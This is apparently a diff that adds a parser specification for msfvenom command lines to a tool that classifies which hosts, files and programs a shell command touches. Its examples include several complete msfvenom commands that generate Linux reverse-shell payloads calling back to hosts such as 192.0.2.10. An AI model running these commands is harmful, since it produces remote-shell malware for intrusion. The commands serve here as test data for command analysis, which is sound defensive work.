@@ -1,0 +1,46 @@
+names: [msfvenom]
+# writes a payload that calls `LHOST=` or listens on `RHOST=`, a datastore key in any case; Metasploit takes the name of
+# an interface of the pod there too (opt_address_local.rb), which is no host
+syntax: keyvalue
+options:
+  "LHOST": &peer {kind: setting, host: {re: "\\A(?!(?:lo|tun|utun|tap|eth|en[ospx]|wl|wg|ppp|br|virbr|bond|vmnet|docker|veth|tailscale|zt)[\\w-]*\\Z)(.+)"}}
+  "RHOST": *peer
+  "lhost": *peer
+  "rhost": *peer
+  "-o": {kind: file, role: written}
+  "--out": {kind: file, role: written}
+  "-p": {kind: setting}
+  "--payload": {kind: setting}
+  "-f": {kind: setting}
+  "--format": {kind: setting}
+  "-e": {kind: setting}
+  "--encoder": {kind: setting}
+  "-a": {kind: setting}
+  "--arch": {kind: setting}
+  "--platform": {kind: setting}
+  "-b": {kind: setting}
+  "--bad-chars": {kind: setting}
+  "-i": {kind: setting}
+  "--iterations": {kind: setting}
+  "-n": {kind: setting}
+  "-s": {kind: setting}
+  "-x": {kind: setting}
+  "--template": {kind: setting}
+  "-c": {kind: setting}
+  "--add-code": {kind: setting}
+  "-v": {kind: setting}
+  "-t": {kind: setting}
+examples:
+  - line: "msfvenom -p linux/x64/shell_reverse_tcp LHOST=kali01 LPORT=4444 -f elf -o s"
+    contacts: [kali01]
+  - line: "msfvenom -p linux/x64/shell_reverse_tcp LHOST=tun0 LPORT=4444 -f elf -o s"
+    contacts: []
+  - line: "msfvenom -p linux/x64/shell_reverse_tcp LHOST=wlp2s0 LPORT=4444 -f elf -o s"
+    contacts: []
+  - line: "msfvenom -p linux/x64/shell_reverse_tcp LHOST=192.0.2.10 LPORT=4444 -f elf -o evil.io --out evil.io"
+    contacts: ["192.0.2.10"]
+    mentions: [evil.io]
+  - line: "A=/opt/x/Gemfile /opt/x/bundle exec /opt/x/msfvenom -p linux/x64/shell_reverse_tcp LHOST=192.0.2.10 -o s"
+    contacts: ["192.0.2.10"]
+    files: {exec: [/opt/x/bundle, /opt/x/msfvenom], written: [s]}
+    runs: [bundle, msfvenom]
